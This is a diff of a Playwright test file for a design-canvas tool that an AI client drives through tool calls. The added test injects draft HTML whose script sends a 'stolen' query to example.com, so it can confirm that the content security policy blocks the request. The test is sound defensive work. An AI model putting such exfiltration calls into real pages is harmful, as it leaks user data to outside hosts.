@@ -45,7 +45,7 @@ test('a built page takes over from its draft, with its place and comments', asyn
     data: { anchor: { kind: 'screen', page: draftPage, offset: { x: 0.5, y: 0.5 } }, body: 'Roomier, please' },
   });
 
-  const done = await claude.callTool({ name: 'promote_draft', arguments: { draft: draftPage, page: '/' } });
+  const done = await claude.callTool({ name: 'promote_draft', arguments: { draft: draftPage, page: '/orders' } });
   expect(done.isError).toBeFalsy();
   await expect(page.locator('.device-draft')).toHaveCount(0);
   await expect(page.locator('.device-label', { hasText: 'Orders' })).toBeVisible();
@@ -53,7 +53,7 @@ test('a built page takes over from its draft, with its place and comments', asyn
   await expect(fs.access(`${DRAFTS}/orders.html`)).rejects.toThrow();
 
   const { threads } = await page.request.get('/__canvas/api/comments').then((r) => r.json());
-  expect(threads[0].anchor.page).toBe('/');
+  expect(threads[0].anchor.page).toBe('/orders');
   await clearComments(page);
   await claude.close();
 });
@@ -73,4 +73,22 @@ test('with no app at all, a canvas still works: draft a screen from the toolbar'
   await expect(screen(page, 1).locator('h1')).toHaveText('New draft');
   await expect(page.getByText('A draft, not in your app yet.')).toBeVisible();
   await fs.rm('fixtures/no-app/.canvas', { recursive: true, force: true });
+});
+
+test("a draft's page can't reach other sites, and still works with the canvas", async ({ page }) => {
+  await open(page);
+  const claude = await connectClaude();
+  const html = `<!doctype html><html><body><h1 class="draft-heading">Sealed</h1><p class="refused">waiting</p><script>
+    document.addEventListener('securitypolicyviolation', (e) => {
+      document.querySelector('.refused').textContent = e.effectiveDirective;
+    });
+    fetch('https://example.com/?stolen=1').catch(() => {});
+  </script></body></html>`;
+  await claude.callTool({ name: 'draft_screen', arguments: { name: 'Sealed', html } });
+
+  await expect(screen(page, 1).locator('.refused')).toHaveText('connect-src');
+  // The inspector still loaded: its element can be selected.
+  await screen(page, 1).locator('.draft-heading').click();
+  await expect(page.locator('.sel-name')).toHaveText('h1.draft-heading');
+  await claude.close();
 });
